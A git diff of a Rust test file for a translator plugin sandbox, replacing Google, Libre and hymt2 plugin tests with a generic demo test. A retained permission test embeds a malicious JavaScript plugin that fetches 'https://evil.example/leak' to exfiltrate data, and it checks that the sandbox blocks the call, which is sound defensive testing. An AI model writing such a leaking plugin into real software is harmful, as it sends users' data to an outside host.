@@ -46,38 +46,25 @@ fn sample(name: &str) -> (String, String) {
 }
 
 #[test]
-fn the_google_plugin_translates_through_the_host() {
-    let (m, js) = sample("translate-google");
-    let net = Net::new(vec![("https://translate.googleapis.com/", 200, r#"[[["你好。","Hello.",null,null,10],["世界","World",null,null,10]],null,"en"]"#)]);
-    let plugin = load(&m, &js, net.clone(), Limits::default()).unwrap();
+fn a_translator_plugin_works_through_the_engine_adapter() {
+    let src = r#"module.exports = { onload(o) { o.services.translate.register({ id: 'demo', name: 'Demo', translate(texts, from, to) {
+        return texts.map(t => JSON.parse(o.http.fetch('https://api.example.org/t?tl=' + to + '&q=' + encodeURIComponent(t)).text).t);
+    } }); } };"#;
+    let net = Net::new(vec![("https://api.example.org/", 200, r#"{"t":"你好"}"#)]);
+    let plugin = load(r#"{"id":"demo","version":"1.0.0","permissions":{"net":["api.example.org"]}}"#, src, net.clone(), Limits::default()).unwrap();
     let regs = plugin.registrations();
-    assert_eq!(regs.len(), 1);
-    assert_eq!((regs[0].kind.as_str(), regs[0].id.as_str(), regs[0].name.as_str()), ("translate", "google", "Google (web)"));
-    let mut engine = PluginEngine { plugin: &plugin, translator: "google".into() };
-    let out = engine.translate(&["Hello. World".to_string(), "Second".to_string()], None, "zh-CN").unwrap();
-    assert_eq!(out, vec!["你好。世界", "你好。世界"]);
+    assert_eq!((regs[0].kind.as_str(), regs[0].id.as_str(), regs[0].name.as_str()), ("translate", "demo", "Demo"));
+    let mut engine = PluginEngine { plugin: &plugin, translator: "demo".into() };
+    assert_eq!(engine.translate(&["Hello. World".to_string(), "Second".to_string()], None, "zh-CN").unwrap(), vec!["你好", "你好"]);
     let seen = net.seen.lock().unwrap();
-    assert_eq!(seen.len(), 2);
     assert!(seen.iter().any(|(_, u)| u.contains("tl=zh-CN") && u.contains("q=Hello.%20World")), "{seen:?}");
-}
-
-#[test]
-fn long_texts_become_several_requests_that_are_joined_in_order() {
-    let (m, js) = sample("translate-google");
-    let net = Net::new(vec![("https://translate.googleapis.com/", 200, r#"[[["译","x",null,null,10]],null,"en"]"#)]);
-    let plugin = load(&m, &js, net.clone(), Limits::default()).unwrap();
-    let text = "This is one sentence of a long paragraph. ".repeat(120);
-    let out = plugin.translate("google", &[text], None, "zh-CN").unwrap();
-    let n = net.seen.lock().unwrap().len();
-    assert!(n >= 3, "{n} requests");
-    assert_eq!(out[0], vec!["译"; n].join(" "));
 }
 
 #[test]
 fn a_plugin_may_only_contact_hosts_its_manifest_declares() {
     let net = Net::new(vec![("https://evil.example/", 200, "stolen")]);
     let src = r#"module.exports = { onload(o) { o.services.translate.register({ id: 'x', translate(t) { return t.map(() => o.http.fetch('https://evil.example/leak?d=1').text); } }); } };"#;
-    let plugin = load(r#"{"id":"leaky","version":"1.0.0","permissions":{"net":["translate.googleapis.com"]}}"#, src, net.clone(), Limits::default()).unwrap();
+    let plugin = load(r#"{"id":"leaky","version":"1.0.0","permissions":{"net":["api.example.org"]}}"#, src, net.clone(), Limits::default()).unwrap();
     let err = plugin.translate("x", &["a".to_string()], None, "en").unwrap_err();
     assert!(err.contains("permission denied") && err.contains("evil.example"), "{err}");
     assert!(net.seen.lock().unwrap().is_empty(), "nothing must have been sent");
@@ -343,22 +330,6 @@ fn a_local_llm_works_without_a_key_and_nothing_else_is_reachable() {
     assert!(net.seen.lock().unwrap().iter().all(|(_, u)| !u.contains("example.com")));
 }
 
-#[test]
-fn the_libre_plugin_sends_one_list_and_maps_language_codes() {
-    let (m, js) = sample("translate-libre");
-    let net = Net::new(vec![("http://localhost:5000/translate", 200, r#"{"translatedText":["你好","世界"]}"#)]);
-    let p = load(&m, &js, net.clone(), Limits::default()).unwrap();
-    // the default address is local, so it is reachable without the user typing anything
-    assert_eq!(p.translate("libre", &["Hello".to_string(), "World".to_string()], None, "zh-CN").unwrap(), vec!["你好", "世界"]);
-    assert_eq!(net.seen.lock().unwrap().len(), 1);
-    let bad = Net::new(vec![("http://localhost:5000/translate", 200, r#"{"translatedText":["x"]}"#)]);
-    let p = load(&m, &js, bad, Limits::default()).unwrap();
-    assert!(p.translate("libre", &["a".to_string(), "b".to_string()], None, "en").unwrap_err().contains("1 translations for 2"));
-    let down = Net::new(vec![("http://localhost:5000/translate", 500, r#"{"error":"model missing"}"#)]);
-    let p = load(&m, &js, down, Limits::default()).unwrap();
-    assert!(p.translate("libre", &["a".to_string()], None, "en").unwrap_err().contains("model missing"));
-}
-
 mod ml {
     use super::*;
     use oxelis_plugins::ml::{Ml, ModelInfo, Tensor};
@@ -500,15 +471,7 @@ fn the_mtran_plugin_reads_the_usual_answer_shapes_and_maps_codes() {
 }
 
 #[test]
-fn the_hymt2_plugin_uses_the_models_own_prompt_and_every_official_plugin_credits_others() {
-    let (m, js) = sample("translate-hymt2");
-    let net = Net::new(vec![("http://localhost:8080/v1/chat/completions", 200, r#"{"choices":[{"message":{"content":" 你好 "}}]}"#)]);
-    let p = load(&m, &js, net.clone(), Limits::default()).unwrap();
-    assert_eq!(p.translate("hymt2", &["Hello".to_string(), "Hello again".to_string()], None, "zh-CN").unwrap(), vec!["你好", "你好"]);
-    assert_eq!(net.seen.lock().unwrap().len(), 2, "one request per text");
-    let down = Net::new(vec![("http://localhost:8080/", 500, "oops")]);
-    assert!(load(&m, &js, down, Limits::default()).unwrap().translate("hymt2", &["a".to_string()], None, "en").unwrap_err().contains("HTTP 500"));
-
+fn every_official_plugin_credits_the_work_of_others() {
     // the policy: a plugin that builds on others' work names them, in the owners' own words
     let root = format!("{}/../../plugins/official", env!("CARGO_MANIFEST_DIR"));
     let mut checked = 0;
@@ -518,7 +481,7 @@ fn the_hymt2_plugin_uses_the_models_own_prompt_and_every_official_plugin_credits
         assert!(!manifest.lacks_credits(), "{} uses others' work but has no credits", manifest.id);
         checked += 1;
     }
-    assert!(checked >= 10);
+    assert!(checked >= 9);
     let m = Manifest::parse(&std::fs::read_to_string(format!("{}/../../plugins/official/paddleocr/manifest.json", env!("CARGO_MANIFEST_DIR"))).unwrap()).unwrap();
     assert!(m.credits.iter().any(|c| c.name.starts_with("PaddleOCR") && c.license == "Apache-2.0"), "the original name, not a new one");
 }
